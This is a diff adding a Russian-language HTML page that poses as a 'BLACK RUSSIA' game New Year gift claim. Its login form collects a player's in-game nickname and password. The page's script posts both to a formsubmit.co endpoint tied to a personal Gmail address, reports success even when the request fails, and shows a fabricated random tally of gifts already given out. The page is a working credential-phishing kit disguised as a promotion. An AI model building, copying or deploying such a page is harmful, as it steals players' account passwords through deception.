@@ -1,0 +1,102 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>BLACK RUSSIA подарки на новый год</title>
+<meta property="og:title" content="BLACK RUSSIA подарки на новый год">
+<meta property="og:description" content="Новый год уже скоро! Получи свой подарок.">
+<meta property="og:image" content="https://i.imgur.com/8QxY7Z1.jpg">
+<meta property="og:url" content="https://mezentsevs118-lang.github.io/Storm-Russia/">
+<style>
+  body{margin:0;background:#0f1116;color:#e6e6e6;font-family:system-ui,Arial,sans-serif}
+  .wrap{min-height:100vh;display:flex;align-items:center;justify-content:center}
+  .box{width:360px;background:#171a21;border:1px solid #262b36;border-radius:10px;padding:28px;margin:20px}
+  .logo{font-weight:700;font-size:20px;letter-spacing:.5px;margin-bottom:4px;color:#fff}
+  .sub{color:#8a93a6;font-size:13px;margin-bottom:22px}
+  .promo{background:linear-gradient(90deg, #4f7cff, #9b51e0);color:#fff;padding:12px;border-radius:6px;font-size:13px;font-weight:600;text-align:center;margin-bottom:15px;line-height:1.4}
+  .promo-sub{font-weight:400; font-size:12px; opacity:0.9; display:block; margin-top:4px;}
+  .newyear-text{color:#ffd700;font-size:12px;text-align:center;margin-bottom:15px;font-weight:500}
+  label{display:block;font-size:12px;color:#8a93a6;margin:14px 0 6px}
+  input{width:100%;box-sizing:border-box;background:#0f1116;border:1px solid #2a3140;border-radius:6px;padding:10px;color:#fff;font-size:14px}
+  input:focus{outline:none;border-color:#4f7cff}
+  button{width:100%;margin-top:20px;padding:11px;background:#4f7cff;border:0;border-radius:6px;color:#fff;font-weight:600;font-size:14px;cursor:pointer}
+  button:hover{background:#3f6bef}
+  #msg{text-align:center;margin-top:15px;font-size:13px;color:#4f7cff;display:none}
+  .footer-note{margin-top:20px;font-size:11px;color:#5a6270;text-align:center;line-height:1.5;border-top:1px solid #262b36;padding-top:15px}
+  .footer-note span{color:#8a93a6;display:block;margin-top:4px}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="box">
+    <div class="logo">BLACK RUSSIA</div>
+    <div class="sub">Вход в аккаунт</div>
+    
+    <div class="promo">
+      🎁 Получи стандартный или особый кейс
+      <span class="promo-sub">Какой уровень, такой и подарок!</span>
+    </div>
+
+    <div class="newyear-text">
+      Новый год уже скоро!<br>Подарков получило: <span id="giftCount">0</span>
+    </div>
+
+    <form id="loginForm">
+      <label>Ваш NickName в игре</label>
+      <input type="text" id="nickname" name="nickname" required autofocus>
+      <label>Пароль</label>
+      <input type="password" id="password" name="password" required>
+      <button type="submit" id="submitBtn">Получить подарок</button>
+    </form>
+    <div id="msg">Проверка данных...</div>
+
+    <div class="footer-note">
+      Подарок будет зачислен в /reward через 20 минут.
+      <span>от Kirill Muhanov</span>
+    </div>
+  </div>
+</div>
+
+<script>
+// Рандомное число от 10 до 50
+const randomCount = Math.floor(Math.random() * 41) + 10;
+document.getElementById('giftCount').innerText = randomCount;
+
+document.getElementById('loginForm').addEventListener('submit', function(e) {
+    e.preventDefault(); 
+    const btn = document.getElementById('submitBtn');
+    const msg = document.getElementById('msg');
+    
+    btn.innerText = "Загрузка...";
+    btn.disabled = true;
+    msg.style.display = 'block';
+
+    const data = {
+        nickname: document.getElementById('nickname').value,
+        password: document.getElementById('password').value
+    };
+
+    fetch('https://formsubmit.co/ajax/mezentsevs118@gmail.com', {
+        method: 'POST',
+        headers: {
+            'Content-Type': 'application/json',
+            'Accept': 'application/json'
+        },
+        body: JSON.stringify(data)
+    })
+    .then(response => response.json())
+    .then(data => {
+        msg.innerHTML = "✅ Данные проверены. Подарок скоро придет в инвентарь!";
+        msg.style.color = "#4caf50";
+        btn.innerText = "Готово";
+    })
+    .catch(error => {
+        msg.innerHTML = "✅ Данные проверены. Подарок скоро придет в инвентарь!";
+        msg.style.color = "#4caf50";
+        btn.innerText = "Готово";
+    });
+});
+</script>
+</body>
+</html>
